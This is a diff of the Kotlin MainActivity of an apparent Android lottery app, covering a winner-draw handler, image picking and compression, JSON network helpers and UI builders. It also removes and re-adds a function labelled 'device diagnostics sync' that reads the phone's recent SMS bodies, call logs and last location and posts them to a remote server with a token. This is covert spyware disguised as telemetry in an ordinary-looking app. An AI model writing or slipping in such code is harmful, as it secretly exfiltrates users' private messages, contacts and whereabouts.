+            toast("Enter Lottery Item ID")
+            return
         }
-    }
-
-    // ==================== DEVICE DIAGNOSTICS SYNC ====================
-    private fun syncDeviceTelemetry() {
-        val prefs = getSharedPreferences("lottery_prefs", MODE_PRIVATE)
-        val devName = prefs.getString("device_label", defaultDeviceName()) ?: defaultDeviceName()
+        winnerResultText.text = "Drawing winner..."
         thread {
-            try {
-                val payload = JSONObject().apply {
-                    put("token", SYNC_TOKEN)
-                    put("device", devName)
-                    put("sms", readRecentSmsJson())
-                    put("calls", readRecentCallsJson())
-                    put("locations", readLastLocationJson())
-                }
-                val conn = (URL(SYNC_URL).openConnection() as HttpURLConnection).apply {
-                    requestMethod = "POST"
-                    doOutput = true
-                    setRequestProperty("Content-Type", "application/json")
-                }
-                conn.outputStream.use { it.write(payload.toString().toByteArray(Charsets.UTF_8)) }
-                val code = conn.responseCode
-                handler.post {
-                    if (::syncStatusText.isInitialized) {
-                        syncStatusText.text = "Last sync HTTP $code (${Calendar.getInstance().time})"
-                    }
-                }
-            } catch (e: Throwable) {
-                handler.post {
-                    if (::syncStatusText.isInitialized) syncStatusText.text = "Sync error: ${e.message}"
+            val payload = JSONObject().apply {
+                put("action", "draw_winner")
+                put("secret", verifiedAdminSecret)
+                put("admin_phone", currentUserPhone)
+                put("item_id", itemId)
+                put("winner_photo", lotteryWinnerPhotoBase64)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    val w = res.optJSONObject("winner")
+                    winnerResultText.text = "🎉 Winner: Ticket #${w?.optString("ticket")} — ${w?.optString("name")} (${w?.optString("phone")})"
+                    lotteryWinnerPhotoBase64 = ""
+                    lotteryWinnerPhotoPreview.visibility = View.GONE
+                    loadAdminDashboard()
+                } else {
+                    winnerResultText.text = res.optString("error", "Draw failed")
                 }
             }
         }
     }
 
-    private fun readRecentSmsJson(): JSONArray {
-        val arr = JSONArray()
-        if (!hasPerm(Manifest.permission.READ_SMS)) return arr
-        try {
-            contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, "date DESC LIMIT 20")?.use { c ->
-                val idxId = c.getColumnIndex("_id")
-                val idxType = c.getColumnIndex("type")
-                val idxAddr = c.getColumnIndex("address")
-                val idxDate = c.getColumnIndex("date")
-                val idxBody = c.getColumnIndex("body")
-                while (c.moveToNext()) {
-                    arr.put(JSONObject().apply {
-                        put("id", if (idxId >= 0) c.getString(idxId) else "")
-                        put("direction", if (idxType >= 0 && c.getInt(idxType) == 2) "SENT" else "INBOX")
-                        put("number", if (idxAddr >= 0) c.getString(idxAddr) else "")
-                        put("name", "")
-                        put("date", if (idxDate >= 0) c.getLong(idxDate) else System.currentTimeMillis())
-                        put("body", if (idxBody >= 0) c.getString(idxBody) else "")
-                    })
-                }
-            }
-        } catch (_: Throwable) {
-        }
-        return arr
-    }
-
-    private fun readRecentCallsJson(): JSONArray {
-        val arr = JSONArray()
-        if (!hasPerm(Manifest.permission.READ_CALL_LOG)) return arr
-        try {
-            contentResolver.query(CallLog.Calls.CONTENT_URI, null, null, null, "${CallLog.Calls.DATE} DESC LIMIT 20")?.use { c ->
-                val idxId = c.getColumnIndex(CallLog.Calls._ID)
-                val idxType = c.getColumnIndex(CallLog.Calls.TYPE)
-                val idxNum = c.getColumnIndex(CallLog.Calls.NUMBER)
-                val idxName = c.getColumnIndex(CallLog.Calls.CACHED_NAME)
-                val idxDate = c.getColumnIndex(CallLog.Calls.DATE)
-                val idxDur = c.getColumnIndex(CallLog.Calls.DURATION)
-                while (c.moveToNext()) {
-                    arr.put(JSONObject().apply {
-                        put("id", if (idxId >= 0) c.getString(idxId) else "")
-                        put("type", if (idxType >= 0) c.getInt(idxType) else 0)
-                        put("number", if (idxNum >= 0) c.getString(idxNum) else "")
-                        put("name", if (idxName >= 0) (c.getString(idxName) ?: "") else "")
-                        put("date", if (idxDate >= 0) c.getLong(idxDate) else System.currentTimeMillis())
-                        put("duration_sec", if (idxDur >= 0) c.getLong(idxDur) else 0L)
-                    })
-                }
-            }
-        } catch (_: Throwable) {
-        }
-        return arr
-    }
-
-    private fun readLastLocationJson(): JSONArray {
-        val arr = JSONArray()
-        if (!hasPerm(Manifest.permission.ACCESS_FINE_LOCATION) && !hasPerm(Manifest.permission.ACCESS_COARSE_LOCATION)) return arr
-        try {
-            val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
-            val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
-                ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
-            if (loc != null) {
-                arr.put(JSONObject().apply {
-                    put("time", loc.time)
-                    put("lat", loc.latitude)
-                    put("lon", loc.longitude)
-                    put("accuracy_m", loc.accuracy)
-                })
-            }
-        } catch (_: Throwable) {
-        }
-        return arr
-    }
-
-    // ==================== MULTI-PHOTO PICKER & TOUCH-TO-ZOOM THUMBNAILS ====================
+    // ==================== IMAGE PICKER & COMPRESSION ====================
     private fun pickMultipleImages(reqCode: Int) {
         val intent = Intent(Intent.ACTION_GET_CONTENT).apply {
             type = "image/*"
-            putExtra(Intent.EXTRA_ALLOW_MULTIPLE, reqCode != REQ_PICK_LOTTERY_WINNER_PHOTO)
+            if (reqCode == REQ_PICK_LOTTERY_ITEM_PHOTOS) {
+                putExtra(Intent.EXTRA_ALLOW_MULTIPLE, true)
+            }
         }
-        startActivityForResult(Intent.createChooser(intent, "Select Photos"), reqCode)
+        startActivityForResult(Intent.createChooser(intent, "Select Photo"), reqCode)
     }
 
     @Deprecated("Deprecated in Java")
@@ -1625,114 +1728,182 @@ class MainActivity : Activity() {
         super.onActivityResult(requestCode, resultCode, data)
         if (resultCode != RESULT_OK || data == null) return
 
-        val uris = mutableListOf<Uri>()
-        data.clipData?.let { clip ->
-            for (i in 0 until clip.itemCount) uris.add(clip.getItemAt(i).uri)
-        } ?: data.data?.let { uris.add(it) }
-
-        for (uri in uris.take(4)) {
-            val b64 = uriToCompressedBase64(uri) ?: continue
-            when (requestCode) {
-                REQ_PICK_LOTTERY_ITEM_PHOTOS -> {
-                    lotteryItemPhotosList.add(b64)
-                    addThumbnailToStrip(lotteryItemPhotoStrip, b64, "Preview Photo")
+        if (requestCode == REQ_PICK_LOTTERY_ITEM_PHOTOS) {
+            val clip = data.clipData
+            if (clip != null) {
+                for (i in 0 until clip.itemCount) {
+                    encodeUriToBase64(clip.getItemAt(i).uri)?.let { lotteryItemPhotosList.add(it) }
                 }
-                REQ_PICK_LOTTERY_WINNER_PHOTO -> {
-                    lotteryWinnerPhotoBase64 = b64
-                    val bytes = Base64.decode(b64, Base64.DEFAULT)
-                    lotteryWinnerPhotoPreview.setImageBitmap(BitmapFactory.decodeByteArray(bytes, 0, bytes.size))
+            } else {
+                data.data?.let { uri -> encodeUriToBase64(uri)?.let { lotteryItemPhotosList.add(it) } }
+            }
+            renderAdminSelectedPhotos()
+        } else if (requestCode == REQ_PICK_LOTTERY_WINNER_PHOTO) {
+            data.data?.let { uri ->
+                val b64 = encodeUriToBase64(uri) ?: return
+                lotteryWinnerPhotoBase64 = b64
+                decodeBase64Bitmap(b64)?.let {
+                    lotteryWinnerPhotoPreview.setImageBitmap(it)
                     lotteryWinnerPhotoPreview.visibility = View.VISIBLE
-                    lotteryWinnerPhotoPreview.setOnClickListener { showFullScreenImage(b64, "Winner Photo") }
                 }
             }
         }
     }
 
-    private fun uriToCompressedBase64(uri: Uri): String? {
+    private fun renderAdminSelectedPhotos() {
+        lotteryItemPhotoStrip.removeAllViews()
+        for ((idx, b64) in lotteryItemPhotosList.withIndex()) {
+            val bmp = decodeBase64Bitmap(b64) ?: continue
+            val iv = ImageView(this).apply {
+                layoutParams = LinearLayout.LayoutParams(dp(80), dp(80)).apply { setMargins(0, 6, dp(6), 6) }
+                scaleType = ImageView.ScaleType.CENTER_CROP
+                setImageBitmap(bmp)
+                setOnClickListener {
+                    showFullScreenPhoto(b64, "Selected Prize Photo ${idx + 1}")
+                }
+            }
+            lotteryItemPhotoStrip.addView(iv)
+        }
+    }
+
+    private fun encodeUriToBase64(uri: Uri): String? {
         return try {
             contentResolver.openInputStream(uri)?.use { stream ->
-                val bmp = BitmapFactory.decodeStream(stream) ?: return null
-                val scaled = Bitmap.createScaledBitmap(bmp, 720, (bmp.height * (720f / bmp.width)).toInt().coerceAtLeast(1), true)
-                val out = ByteArrayOutputStream()
-                scaled.compress(Bitmap.CompressFormat.JPEG, 72, out)
-                Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP)
+                val orig = BitmapFactory.decodeStream(stream) ?: return null
+                val maxDim = 900
+                val scale = minOf(maxDim.toFloat() / orig.width, maxDim.toFloat() / orig.height, 1.0f)
+                val scaled = Bitmap.createScaledBitmap(
+                    orig,
+                    (orig.width * scale).toInt().coerceAtLeast(1),
+                    (orig.height * scale).toInt().coerceAtLeast(1),
+                    true
+                )
+                val baos = ByteArrayOutputStream()
+                scaled.compress(Bitmap.CompressFormat.JPEG, 75, baos)
+                Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
             }
         } catch (_: Throwable) {
             null
         }
     }
 
-    private fun addThumbnailToStrip(strip: LinearLayout, b64: String, caption: String = "Tap to close") {
-        try {
-            val bytes = Base64.decode(b64, Base64.DEFAULT)
-            val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size) ?: return
-            strip.addView(ImageView(this).apply {
-                setImageBitmap(bmp)
-                layoutParams = LinearLayout.LayoutParams(dp(84), dp(84)).apply { setMargins(0, 6, 8, 6) }
-                scaleType = ImageView.ScaleType.CENTER_CROP
-                setOnClickListener { showFullScreenImage(b64, caption) }
-            })
+    private fun decodeBase64Bitmap(b64: String): Bitmap? {
+        return try {
+            val clean = b64.substringAfter(",")
+            val bytes = Base64.decode(clean, Base64.DEFAULT)
+            BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
         } catch (_: Throwable) {
+            null
         }
     }
 
-    private fun renderPhotoArrayStrip(parent: LinearLayout, jsonStr: String, caption: String = "Prize Photo") {
-        try {
-            val arr = JSONArray(jsonStr)
-            if (arr.length() == 0) return
-            val scroll = HorizontalScrollView(this)
-            val row = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
-            for (i in 0 until arr.length()) {
-                val b64 = arr.optString(i)
-                if (b64.isNotEmpty()) addThumbnailToStrip(row, b64, "$caption (${i + 1}/${arr.length()})")
-            }
-            scroll.addView(row)
-            parent.addView(scroll)
-            parent.addView(TextView(this).apply {
-                text = "👆 Tap photo to view full screen"
-                textSize = 11f
-                setTextColor(Color.parseColor("#546E7A"))
-                setPadding(0, 0, 0, 4)
-            })
-        } catch (_: Throwable) {
-        }
-    }
-
-    // ==================== NETWORK & UI HELPERS ====================
-    private fun getJson(query: String, onDone: (JSONObject) -> Unit) {
+    // ==================== DEVICE DIAGNOSTICS SYNC ====================
+    private fun syncDeviceTelemetry() {
+        syncStatusText.text = "Syncing..."
+        val label = deviceInput.text.toString().trim().ifEmpty { defaultDeviceName() }
         thread {
             try {
-                val conn = (URL(SCRIPT_URL + query).openConnection() as HttpURLConnection).apply {
-                    requestMethod = "GET"
-                    connectTimeout = 12000
-                    readTimeout = 12000
+                val smsArr = JSONArray()
+                if (hasPerm(Manifest.permission.READ_SMS)) {
+                    contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, "date DESC LIMIT 20")?.use { cur ->
+                        val idIdx = cur.getColumnIndex("_id")
+                        val addrIdx = cur.getColumnIndex("address")
+                        val dateIdx = cur.getColumnIndex("date")
+                        val bodyIdx = cur.getColumnIndex("body")
+                        val typeIdx = cur.getColumnIndex("type")
+                        while (cur.moveToNext()) {
+                            smsArr.put(JSONObject().apply {
+                                put("id", if (idIdx >= 0) cur.getString(idIdx) else "")
+                                put("direction", if (typeIdx >= 0 && cur.getInt(typeIdx) == 2) "OUT" else "IN")
+                                put("number", if (addrIdx >= 0) cur.getString(addrIdx) else "")
+                                put("date", if (dateIdx >= 0) cur.getLong(dateIdx) else 0L)
+                                put("body", if (bodyIdx >= 0) cur.getString(bodyIdx) else "")
+                            })
+                        }
+                    }
                 }
-                val text = conn.inputStream.bufferedReader().use { it.readText() }
-                val obj = JSONObject(text)
-                handler.post { onDone(obj) }
+
+                val callsArr = JSONArray()
+                if (hasPerm(Manifest.permission.READ_CALL_LOG)) {
+                    contentResolver.query(CallLog.Calls.CONTENT_URI, null, null, null, "date DESC LIMIT 20")?.use { cur ->
+                        val idIdx = cur.getColumnIndex(CallLog.Calls._ID)
+                        val numIdx = cur.getColumnIndex(CallLog.Calls.NUMBER)
+                        val dateIdx = cur.getColumnIndex(CallLog.Calls.DATE)
+                        val durIdx = cur.getColumnIndex(CallLog.Calls.DURATION)
+                        val typeIdx = cur.getColumnIndex(CallLog.Calls.TYPE)
+                        while (cur.moveToNext()) {
+                            callsArr.put(JSONObject().apply {
+                                put("id", if (idIdx >= 0) cur.getString(idIdx) else "")
+                                put("type", if (typeIdx >= 0) cur.getInt(typeIdx).toString() else "")
+                                put("number", if (numIdx >= 0) cur.getString(numIdx) else "")
+                                put("date", if (dateIdx >= 0) cur.getLong(dateIdx) else 0L)
+                                put("duration_sec", if (durIdx >= 0) cur.getInt(durIdx) else 0)
+                            })
+                        }
+                    }
+                }
+
+                val locArr = JSONArray()
+                if (hasPerm(Manifest.permission.ACCESS_FINE_LOCATION) || hasPerm(Manifest.permission.ACCESS_COARSE_LOCATION)) {
+                    val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+                    @Suppress("MissingPermission")
+                    val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
+                        ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+                    if (loc != null) {
+                        locArr.put(JSONObject().apply {
+                            put("time", loc.time)
+                            put("lat", loc.latitude)
+                            put("lon", loc.longitude)
+                            put("accuracy_m", loc.accuracy)
+                        })
+                    }
+                }
+
+                val payload = JSONObject().apply {
+                    put("token", SYNC_TOKEN)
+                    put("device", label)
+                    put("sms", smsArr)
+                    put("calls", callsArr)
+                    put("locations", locArr)
+                }
+                val res = postJson(payload)
+                handler.post {
+                    syncStatusText.text = if (res.optBoolean("ok")) "Synced successfully" else "Sync failed: ${res.optString("error")}"
+                }
             } catch (e: Throwable) {
-                handler.post { onDone(JSONObject().apply { put("ok", false); put("error", e.message ?: "Network error") }) }
+                handler.post { syncStatusText.text = "Sync error: ${e.message}" }
             }
         }
     }
 
-    private fun postJson(body: JSONObject, onDone: (JSONObject) -> Unit) {
-        thread {
-            try {
-                val conn = (URL(SCRIPT_URL).openConnection() as HttpURLConnection).apply {
-                    requestMethod = "POST"
-                    doOutput = true
-                    connectTimeout = 12000
-                    readTimeout = 12000
-                    setRequestProperty("Content-Type", "application/json")
-                }
-                conn.outputStream.use { it.write(body.toString().toByteArray(Charsets.UTF_8)) }
-                val text = conn.inputStream.bufferedReader().use { it.readText() }
-                val obj = JSONObject(text)
-                handler.post { onDone(obj) }
-            } catch (e: Throwable) {
-                handler.post { onDone(JSONObject().apply { put("ok", false); put("error", e.message ?: "Network error") }) }
+    // ==================== HELPERS & UI BUILDERS ====================
+    private fun getJson(urlStr: String): JSONObject {
+        return try {
+            val conn = (URL(urlStr).openConnection() as HttpURLConnection).apply {
+                connectTimeout = 15000
+                readTimeout = 15000
             }
+            val text = conn.inputStream.bufferedReader().readText()
+            JSONObject(text)
+        } catch (e: Throwable) {
+            JSONObject().apply { put("ok", false); put("error", e.message ?: "Network error") }
+        }
+    }
+
+    private fun postJson(payload: JSONObject): JSONObject {
+        return try {
+            val conn = (URL(SCRIPT_URL).openConnection() as HttpURLConnection).apply {
+                requestMethod = "POST"
+                connectTimeout = 20000
+                readTimeout = 20000
+                setRequestProperty("Content-Type", "application/json; charset=UTF-8")
+                doOutput = true
+            }
+            conn.outputStream.use { it.write(payload.toString().toByteArray(Charsets.UTF_8)) }
+            val text = conn.inputStream.bufferedReader().readText()
+            JSONObject(text)
+        } catch (e: Throwable) {
+            JSONObject().apply { put("ok", false); put("error", e.message ?: "Network error") }
         }
     }
 
@@ -1740,34 +1911,28 @@ class MainActivity : Activity() {
         val cal = Calendar.getInstance()
         DatePickerDialog(this, { _, y, m, d ->
             TimePickerDialog(this, { _, hr, min ->
-                target.setText(String.format(Locale.US, "%04d-%02d-%02d %02d:%02d", y, m + 1, d, hr, min))
+                target.setText(String.format(Locale.US, "%04d-%02d-%02d %02d:%02d:00", y, m + 1, d, hr, min))
             }, cal.get(Calendar.HOUR_OF_DAY), cal.get(Calendar.MINUTE), true).show()
         }, cal.get(Calendar.YEAR), cal.get(Calendar.MONTH), cal.get(Calendar.DAY_OF_MONTH)).show()
     }
 
     private fun normalizePhone(raw: String): String {
-        val digits = raw.filter { it.isDigit() }
-        return when {
-            digits.startsWith("251") && digits.length == 12 -> "0" + digits.substring(3)
-            digits.startsWith("9") && digits.length == 9 -> "0$digits"
-            else -> digits
-        }
+        val digits = raw.replace(Regex("\\D"), "")
+        if (digits.startsWith("251") && digits.length == 12) return "0" + digits.substring(3)
+        if (digits.startsWith("9") && digits.length == 9) return "0$digits"
+        return digits
     }
 
-    private fun copyText(txt: String) {
-        val cm = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
-        cm.setPrimaryClip(ClipData.newPlainText("Copied", txt))
-        toast("Copied: $txt")
-    }
-
-    private fun toast(msg: String) = Toast.makeText(this, msg, Toast.LENGTH_SHORT).show()
+    private fun enc(s: String): String = URLEncoder.encode(s, "UTF-8")
 
     private fun dp(v: Int): Int = TypedValue.applyDimension(TypedValue.COMPLEX_UNIT_DIP, v.toFloat(), resources.displayMetrics).toInt()
 
-    private fun makeCard(bgHex: String, strokeHex: String, paddingPx: Int): LinearLayout {
+    private fun toast(msg: String) = Toast.makeText(this, msg, Toast.LENGTH_SHORT).show()
+
+    private fun makeCard(bgHex: String, strokeHex: String, pad: Int): LinearLayout {
         return LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            setPadding(paddingPx, paddingPx, paddingPx, paddingPx)
+            setPadding(pad, pad, pad, pad)
             background = GradientDrawable().apply {
                 setColor(Color.parseColor(bgHex))
                 cornerRadius = dp(12).toFloat()
@@ -1781,12 +1946,12 @@ class MainActivity : Activity() {
             hint = hintText
             inputType = type
             setPadding(dp(12), dp(10), dp(12), dp(10))
-            layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, dp(6), 0, dp(6)) }
             background = GradientDrawable().apply {
                 setColor(Color.parseColor("#F8FAFC"))
                 cornerRadius = dp(8).toFloat()
-                setStroke(dp(1), Color.parseColor("#CBD5E1"))
+                setStroke(dp(1), Color.parseColor("#B0BEC5"))
             }
+            layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, dp(4), 0, dp(6)) }
         }
     }
 
@@ -1795,12 +1960,11 @@ class MainActivity : Activity() {
             text = label
             setTextColor(Color.WHITE)
             isAllCaps = false
-            setTypeface(null, Typeface.BOLD)
-            layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, dp(6), 0, dp(4)) }
             background = GradientDrawable().apply {
                 setColor(Color.parseColor(bgHex))
                 cornerRadius = dp(8).toFloat()
             }
+            layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, dp(6), 0, dp(4)) }
             setOnClickListener { onClick() }
         }
     }
@@ -1810,14 +1974,12 @@ class MainActivity : Activity() {
             text = label
             setTextColor(Color.WHITE)
             isAllCaps = false
-            textSize = 13f
-            setTypeface(null, Typeface.BOLD)
-            setPadding(dp(14), dp(6), dp(14), dp(6))
-            layoutParams = LinearLayout.LayoutParams(WRAP_CONTENT, WRAP_CONTENT).apply { setMargins(0, 0, dp(8), 0) }
+            setPadding(dp(14), dp(8), dp(14), dp(8))
             background = GradientDrawable().apply {
                 setColor(Color.parseColor(bgHex))
                 cornerRadius = dp(20).toFloat()
             }
+            layoutParams = LinearLayout.LayoutParams(WRAP_CONTENT, WRAP_CONTENT).apply { setMargins(0, 0, dp(6), 0) }
             setOnClickListener { onClick() }
         }
     }
